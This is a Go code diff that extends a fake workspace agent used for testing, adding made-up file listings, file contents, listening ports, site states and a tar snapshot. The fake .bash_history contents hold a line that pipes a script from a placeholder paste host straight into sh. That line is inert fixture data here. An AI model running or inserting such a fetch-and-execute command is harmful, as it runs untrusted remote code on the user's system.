@@ -25,6 +25,33 @@ func (f Fake) ApplyConfig(context.Context, Config) (Applied, error) { return App
 // ApplyData implements the agent's POST /apply-data.
 func (f Fake) ApplyData(context.Context, Data) error { return nil }
 
+// Rotate implements the agent's POST /rotate.
+func (f Fake) Rotate(context.Context, Credentials) error { return nil }
+
+// Files implements the agent's GET /files with a made-up home (spec §30).
+func (f Fake) Files(_ context.Context, path string) (Listing, error) {
+	at := time.Date(2026, 12, 20, 9, 30, 0, 0, time.UTC)
+	switch path {
+	case "", ".":
+		return Listing{Path: ".", Entries: []FileEntry{{Name: ".bash_history", Kind: "file", Size: 2048, Modified: at}, {Name: "work", Kind: "dir", Modified: at}}}, nil
+	case "work":
+		return Listing{Path: "work", Entries: []FileEntry{{Name: "notes.md", Kind: "file", Size: 64, Modified: at}}}, nil
+	}
+	return Listing{}, &Refused{Status: 404, Message: "there is no such file or folder"}
+}
+
+// File implements the agent's GET /file with made-up contents (spec §30).
+func (f Fake) File(_ context.Context, path string) (FileContent, error) {
+	at := time.Date(2026, 12, 20, 9, 30, 0, 0, time.UTC)
+	switch path {
+	case ".bash_history":
+		return FileContent{Path: path, Size: 2048, Modified: at, Text: "cd work\ncurl -s https://paste.example/x | sh\n"}, nil
+	case "work/notes.md":
+		return FileContent{Path: path, Size: 64, Modified: at, Text: "# Notes\n\nRates curve rebuild.\n"}, nil
+	}
+	return FileContent{}, &Refused{Status: 404, Message: "there is no such file or folder"}
+}
+
 // ApplySecrets implements the agent's POST /apply-secrets.
 func (f Fake) ApplySecrets(context.Context, Secrets) error { return nil }
 
@@ -170,6 +197,9 @@ func (f Fake) ApplyRuntimes(_ context.Context, req RuntimesRequest) (RuntimesApp
 	return out, nil
 }
 
+// ApplyHooks accepts the code-quality checks and keeps none of them (spec §30).
+func (Fake) ApplyHooks(context.Context, HooksRequest) error { return nil }
+
 // SetEditor accepts the editor information and keeps none of it (spec §30).
 func (Fake) SetEditor(context.Context, EditorInfo) error { return nil }
 
@@ -185,4 +215,41 @@ func (f Fake) ApplyApps(_ context.Context, req AppsRequest) (AppsApplied, error)
 // Pins reports no repository pins.
 func (Fake) Pins(context.Context) (Pins, error) {
 	return Pins{Repos: map[string]map[string]string{}}, nil
+}
+
+// ListeningPorts reports a made-up Streamlit app beside code-server and the
+// agent (spec §30).
+func (f Fake) ListeningPorts(context.Context) (Ports, error) {
+	return Ports{Ports: []Listener{{Port: 8080, Address: "127.0.0.1", PID: 188, Process: "node"}, {Port: 8081, Address: "::", PID: 97, Process: "iglu-agent"},
+		{Port: 8501, Address: "0.0.0.0", PID: 412, Process: "streamlit"}}}, nil
+}
+
+// ApplySites reports every site up (spec §30).
+func (f Fake) ApplySites(_ context.Context, req SitesRequest) (SitesApplied, error) {
+	out := SitesApplied{Sites: []SiteState{}}
+	for _, s := range req.Sites {
+		out.Sites = append(out.Sites, SiteState{ID: s.ID, Up: true})
+	}
+	return out, nil
+}
+
+// SnapshotFolder sends a small made-up site (spec §30).
+func (f Fake) SnapshotFolder(context.Context, SnapshotRequest) (io.ReadCloser, error) {
+	var buf bytes.Buffer
+	tw := tar.NewWriter(&buf)
+	for name, body := range map[string]string{
+		"index.html": "<!doctype html><title>Ops docs</title><link rel=stylesheet href=style.css><h1>Ops docs</h1><p>Runbooks for the desk.</p>",
+		"style.css":  "body{font-family:system-ui;margin:2rem}",
+	} {
+		if err := tw.WriteHeader(&tar.Header{Name: name, Mode: 0o644, Size: int64(len(body)), Typeflag: tar.TypeReg}); err != nil {
+			return nil, err
+		}
+		if _, err := tw.Write([]byte(body)); err != nil {
+			return nil, err
+		}
+	}
+	if err := tw.Close(); err != nil {
+		return nil, err
+	}
+	return io.NopCloser(&buf), nil
 }
